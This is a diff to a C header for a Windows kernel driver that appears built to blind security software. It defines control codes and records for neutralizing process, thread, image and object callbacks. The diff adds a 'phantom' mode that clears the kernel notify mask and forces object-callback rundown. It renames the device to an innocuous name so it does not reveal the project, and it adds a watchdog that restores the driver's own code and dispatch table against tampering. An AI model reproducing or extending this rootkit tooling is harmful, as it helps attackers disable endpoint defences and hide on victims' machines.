@@ -15,11 +15,12 @@
 #include <windows.h>
 #endif
 
-#define KPP_DRIVER_VERSION      0x0100u
+#define KPP_DRIVER_VERSION      0x0201u
 
-#define KPP_DEVICE_NAME         L"\\Device\\KppPhantom"
-#define KPP_SYMLINK_NAME        L"\\DosDevices\\KppPhantom"
-#define KPP_WIN32_DEVICE_PATH   L"\\\\.\\KppPhantom"
+/* The control device intentionally does not carry the project name. */
+#define KPP_DEVICE_NAME         L"\\Device\\CtxSvc"
+#define KPP_SYMLINK_NAME        L"\\DosDevices\\CtxSvc"
+#define KPP_WIN32_DEVICE_PATH   L"\\\\.\\CtxSvc"
 
 #define KPP_IOCTL_GET_INFO      CTL_CODE(FILE_DEVICE_UNKNOWN, 0x800, METHOD_BUFFERED, FILE_READ_ACCESS)
 #define KPP_IOCTL_ENUM_NOTIFY   CTL_CODE(FILE_DEVICE_UNKNOWN, 0x801, METHOD_BUFFERED, FILE_READ_ACCESS)
@@ -32,6 +33,9 @@
 #define KPP_IOCTL_PATCH_STATUS  CTL_CODE(FILE_DEVICE_UNKNOWN, 0x806, METHOD_BUFFERED, FILE_READ_ACCESS)
 #define KPP_IOCTL_RESTORE_ALL   CTL_CODE(FILE_DEVICE_UNKNOWN, 0x807, METHOD_BUFFERED, FILE_READ_ACCESS)
 #define KPP_IOCTL_RESTORE_ONE   CTL_CODE(FILE_DEVICE_UNKNOWN, 0x808, METHOD_BUFFERED, FILE_READ_ACCESS)
+#define KPP_IOCTL_RUNTIME_STATUS CTL_CODE(FILE_DEVICE_UNKNOWN, 0x809, METHOD_BUFFERED, FILE_READ_ACCESS)
+#define KPP_IOCTL_GUARD_STATUS   CTL_CODE(FILE_DEVICE_UNKNOWN, 0x80A, METHOD_BUFFERED, FILE_READ_ACCESS)
+#define KPP_IOCTL_GUARD_VERIFY   CTL_CODE(FILE_DEVICE_UNKNOWN, 0x80B, METHOD_BUFFERED, FILE_READ_ACCESS)
 
 #define KPP_PATCH_MAX           384u
 
@@ -42,17 +46,26 @@
  * 8-byte little-endian code head (first bytes are what changed). */
 #define KPP_PATCH_KIND_ENTRY_VOID 3u  /* C3 at entry (VOID callback) */
 #define KPP_PATCH_KIND_ENTRY_ZERO 4u  /* 33 C0 C3 at entry (OB pre-op) */
+/* Phantom-mode patches: no callback pointer or callback code is modified.
+ *   MASK_NOTIFY: Field = PspNotifyEnableMask, Original = value found,
+ *                Replacement = bits cleared (restore ORs them back).
+ *   OB_RUNDOWN : Field = op block rundown ref (+0x38), Original = value found,
+ *                Replacement = completed value (1). */
+#define KPP_PATCH_KIND_MASK_NOTIFY 5u
+#define KPP_PATCH_KIND_OB_RUNDOWN  6u
 
 /* Replacement source for the neutralization stubs. */
 #define KPP_HIDE_MODE_OWN       0u  /* stubs inside this driver */
 #define KPP_HIDE_MODE_NT        1u  /* real ntoskrnl function: xor eax,eax; ret */
 #define KPP_HIDE_MODE_GHOST     2u  /* entry disarm in place; pointers untouched */
+#define KPP_HIDE_MODE_PHANTOM   3u  /* notify mask + OB rundown; zero code edits */
 
 /* KPP_PATCH_RECORD.Table */
 #define KPP_PATCH_TABLE_PROCESS 0u
 #define KPP_PATCH_TABLE_THREAD  1u
 #define KPP_PATCH_TABLE_IMAGE   2u
 #define KPP_PATCH_TABLE_OB      3u
+#define KPP_PATCH_TABLE_NOTIFY_MASK 4u
 
 /* The notify tables are fixed arrays of 64 EX_CALLBACK pointers each. */
 #define KPP_NOTIFY_SLOTS        64u
@@ -183,5 +196,47 @@ typedef struct _KPP_HIDE_REQUEST {
     ULONG Mode;        /* KPP_HIDE_MODE_* */
     ULONG Reserved;
 } KPP_HIDE_REQUEST;
+
+/* ---- runtime status (neutralization watchdog / notify mask) ------------- */
+
+#define KPP_RUNTIME_FLAG_MASK_RESOLVED  (1u << 0)
+#define KPP_RUNTIME_FLAG_WATCHDOG       (1u << 1)
+
+typedef struct _KPP_RUNTIME_RESPONSE {
+    ULONG     NotifyMaskPatched; /* 1 when mask patch record is active */
+    ULONG     WatchdogRuns;      /* periodic reapply ticks */
+    ULONGLONG NotifyMask;
+    ULONG     NotifyMaskValue;
+    ULONG     Flags;             /* KPP_RUNTIME_FLAG_* */
+} KPP_RUNTIME_RESPONSE;
+
+/* ---- own-callback / IRP self-shield ------------------------------------ */
+
+#define KPP_GUARD_FLAG_INSTALLED          (1u << 0)
+#define KPP_GUARD_FLAG_THREAD             (1u << 1)
+#define KPP_GUARD_FLAG_CODE_GUARDED       (1u << 3)
+#define KPP_GUARD_FLAG_DISPATCH_GUARDED   (1u << 4)
+
+typedef struct _KPP_GUARD_RESPONSE {
+    ULONGLONG DriverObject;
+    ULONGLONG DeviceObject;
+    ULONGLONG DriverStart;
+    ULONG     DriverSize;
+    ULONG     Flags;              /* KPP_GUARD_FLAG_* */
+    ULONG     OwnCallbackEntries; /* entries in enumerable callback registries (0) */
+    ULONG     DispatchSlots;      /* IRP_MJ_* slots snapshotted */
+    ULONG     CodeSections;       /* own executable sections guarded */
+    ULONG     CodeBytes;          /* bytes snapshotted */
+    ULONG     Ticks;              /* watchdog passes completed */
+    ULONG     DispatchRestores;   /* DriverObject/dispatch field restores */
+    ULONG     DeviceRestores;     /* device object field restores */
+    ULONG     SymlinkRestores;    /* DOS symlink re-creations */
+    ULONG     CodePagesRestored;  /* code pages rewritten */
+    ULONG     CodeBytesRestored;  /* code bytes rewritten */
+    ULONG     LastMismatchPages;  /* mismatching pages on the last pass */
+    ULONG     Reserved;
+    ULONG     Reserved2;
+    ULONG     Reserved3;
+} KPP_GUARD_RESPONSE;
 
 #endif /* KPP_IOCTL_H */
